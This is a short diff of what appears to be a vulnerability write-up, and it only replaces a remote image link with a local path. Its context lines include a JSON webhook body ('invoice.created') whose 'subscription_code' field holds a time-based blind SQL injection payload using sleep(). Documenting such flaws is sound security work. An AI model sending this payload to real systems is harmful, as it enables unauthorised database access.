@@ -22,4 +22,4 @@ Accept-Encoding: gzip
 {"env":"1","event":"invoice.created","resource":{"subscription_code":"11111' and (select 1 from (select sleep( if(1=1,6,0) ))x )='"}}
 ```
 
-![image-20240626214430128](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406262144291.png)
+![image-20240626214430128](images/LZCl7202406262144291.png)
